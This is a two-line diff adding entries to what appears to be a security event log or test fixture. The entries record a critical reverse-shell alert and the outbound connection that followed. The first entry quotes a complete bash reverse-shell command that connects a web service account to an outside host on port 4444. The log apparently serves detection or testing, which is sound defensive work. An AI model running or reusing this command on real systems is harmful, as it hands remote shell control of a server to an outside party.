@@ -1,0 +1,2 @@
+1789924220|2026-09-20 17:10:20|process|REVERSE_SHELL|CRITICAL|www-data|local|15400|Suspicious interactive shell spawned by service account: www-data /bin/bash -i >& /dev/tcp/203.0.113.88/4444 0>&1 (PID 15400)
+1789924225|2026-09-20 17:10:25|network|SUSPICIOUS_OUTBOUND|CRITICAL|www-data|203.0.113.88|15400|Outbound connection established to suspicious port: 192.168.1.50:49210 -> 203.0.113.88:4444 (Proc: bash)
